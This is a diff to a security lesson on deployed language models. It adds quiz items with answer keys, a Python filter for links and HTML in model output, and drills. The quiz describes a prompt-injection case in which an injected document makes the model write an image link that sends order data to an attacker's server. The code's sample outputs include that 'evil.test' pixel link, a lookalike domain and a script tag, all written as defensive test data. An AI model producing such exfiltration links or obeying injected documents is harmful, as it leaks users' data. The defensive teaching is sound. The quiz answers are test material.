@@ -52,6 +52,26 @@ quiz:
       - "It is fine if the prompt says 'keep this secret'"
     answer: 1
     explanation: Prompt extraction is common. Keep secrets in your server code, never in the context window.
+  - type: output
+    question: What does this print?
+    code: |
+      allowed = {"shop.test"}
+      for url in ("https://shop.test/a", "https://shop.test.evil.test/a"):
+          host = url.split("//")[1].split("/")[0]
+          print(host in allowed, "shop.test" in url)
+    answer: |
+      True True
+      False True
+    explanation: A substring check accepts the fake domain. Compare the whole host name against an allow list.
+  - type: choice
+    question: An injected document makes the model write an image link to an attacker's server with order data in the URL. Why is this dangerous even without any tools?
+    options:
+      - "Images make answers slower"
+      - "If the chat window loads the image, the browser sends the data in the URL to the attacker without any click"
+      - "Markdown cannot show images"
+      - "It only matters when the temperature is high"
+    answer: 1
+    explanation: Rendering model output can itself leak data. Allow only trusted hosts and escape everything else.
 exercise:
   prompt: >
     Complete `redact(text)` so it replaces Bangladeshi mobile numbers (`01` followed by 9 digits) with `[PHONE]` and
@@ -185,6 +205,55 @@ print(call_tool("admin", "refund_order", {"order_id": 5521}))
 5. `call_tool` checks permissions on every call. When an injected document convinces the model to request a refund
    for Rina, the request is refused - the attack succeeded against the model and still failed against the system.
 
+## Another worked example
+
+The first example guarded input and tools. This one guards **output**. An injected document can make the model
+write a link or image that carries data to an attacker, or raw HTML that runs in the browser.
+
+```python
+import html
+import re
+
+ALLOWED_HOSTS = {"shop.test", "help.shop.test"}
+LINK = re.compile(r"!?\[([^\]]*)\]\((https?://[^)\s]+)\)")
+
+def host_of(url):
+    return url.split("//", 1)[1].split("/", 1)[0].split("?", 1)[0].lower()
+
+def clean_output(text):
+    blocked = []
+    def check(match):
+        label, url = match.group(1), match.group(2)
+        if host_of(url) in ALLOWED_HOSTS:
+            return match.group(0)
+        blocked.append(host_of(url))
+        return f"{label} [link removed]"
+    text = LINK.sub(check, text)
+    return html.escape(text, quote=False), blocked
+
+outputs = [
+    "See our [returns page](https://shop.test/returns).",
+    "Done! ![status](https://evil.test/pixel.png?data=order-5521)",
+    "[Click here](https://shop.test.evil.test/login) <script>alert(1)</script>",
+]
+for raw in outputs:
+    safe, blocked = clean_output(raw)
+    print(safe)
+    if blocked:
+        print("  ALERT blocked:", blocked)
+```
+
+What is new here:
+
+* Links are checked against an **allow list of host names**, not by searching for a substring.
+  `shop.test.evil.test` is therefore blocked.
+* The fake status image would have sent the order number to `evil.test`. It becomes `status [link removed]` and
+  the blocked host is reported as an alert.
+* `html.escape` turns `<script>` into `&lt;script&gt;`, so the browser shows it as text. The first, trusted link
+  passes through unchanged.
+* The pattern only understands Markdown links starting with `http://` or `https://`. It is one layer; the renderer
+  should also refuse to load remote images.
+
 ## Common mistakes
 
 * **Believing the system prompt is a security boundary.** "Never reveal this" is a polite request, not access
@@ -197,6 +266,19 @@ print(call_tool("admin", "refund_order", {"order_id": 5521}))
 * **Logging raw prompts and answers.** They contain personal data; redact and restrict access.
 * **Never testing attacks.** Add injection attempts and data-exfiltration attempts to your evaluation set and run
   them on every release.
+
+## Try it yourself
+
+Three short drills. Each one probes the filter.
+
+1. **Unknown host.** Run `clean_output("[docs](https://docs.test/a)")`.
+   *Expected:* `('docs [link removed]', ['docs.test'])`.
+2. **Capital letters.** Run it on `"[x](HTTPS://evil.test/a)"`, see it pass, then fix the pattern.
+   *Expected after the fix:* `('x [link removed]', ['evil.test'])`.
+3. **A bare URL.** Also remove untrusted URLs that are not written as Markdown links, without touching trusted ones.
+   *Expected:* `go to https://evil.test/a` becomes `go to [link removed]`.
+
+Attack your own filter before someone else does.
 
 ## Mini assignment
 
